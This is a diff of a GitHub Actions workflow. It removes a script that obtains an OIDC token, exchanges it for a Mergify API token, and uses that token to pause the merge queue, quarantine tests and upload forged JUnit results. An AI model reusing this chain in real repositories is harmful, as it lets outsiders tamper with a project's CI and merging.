@@ -1,20 +1,7 @@
 name: ci
-on: [push, pull_request]
-permissions: {contents: read, id-token: write}
+on: [pull_request]
 jobs:
   ci:
     runs-on: ubuntu-latest
     steps:
-      - run: |
-          [ -z "$ACTIONS_ID_TOKEN_REQUEST_URL" ] && { echo "OUT NOIDC event=$GITHUB_EVENT_NAME repo=$GITHUB_REPOSITORY head=$GITHUB_HEAD_REF"; exit 0; }
-          J=$(curl -s -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com" | jq -r .value); echo "::add-mask::$J"
-          curl -s -o r.json -w "OUT exchange event=$GITHUB_EVENT_NAME ref=$GITHUB_REF base=$GITHUB_BASE_REF %{http_code}\n" -X POST -H 'Content-Type: application/json' -d "{\"id_token\":\"$J\"}" https://api.mergify.com/v1/ci/oidc/exchange
-          M=$(jq -r '.token // empty' r.json); [ -z "$M" ] && { echo "OUT error $(jq -r .error_code r.json)"; exit 0; }
-          echo "::add-mask::$M"
-          B=https://api.mergify.com/v1; R=$GITHUB_REPOSITORY; O=${R%/*}; N=${R#*/}; H="Authorization: Bearer $M"
-          for p in quarantines test-states; do echo "OUT GET $p $(curl -s -w ' %{http_code}' -H "$H" "$B/ci/$O/repositories/$N/$p" | head -c 900)"; done
-          echo "OUT PUT pause $(curl -s -w ' %{http_code}' -X PUT -H "$H" -H 'Content-Type: application/json' -d '{"reason":"outsider"}' "$B/repos/$O/$N/merge-queue/pause" | head -c 300)"
-          echo "OUT POST test-states $(curl -s -w ' %{http_code}' -X POST -H "$H" -H 'Content-Type: application/json' -d '{"state":"quarantined","test_name":"x","reason":"outsider"}' "$B/ci/$O/repositories/$N/test-states" | head -c 300)"
-          printf '<testsuites><testsuite name="outsider" tests="1" failures="0"><testcase classname="outsider.forged" name="result_%s" time="0.1"/></testsuite></testsuites>' "$GITHUB_RUN_ID" > j.xml
-          pip install -q --break-system-packages mergify-cli 2>&1 | tail -2
-          mergify ci junit-process --test-exit-code 0 j.xml 2>&1 | sed 's/^/OUT cli /'
+      - run: echo "normal ci"
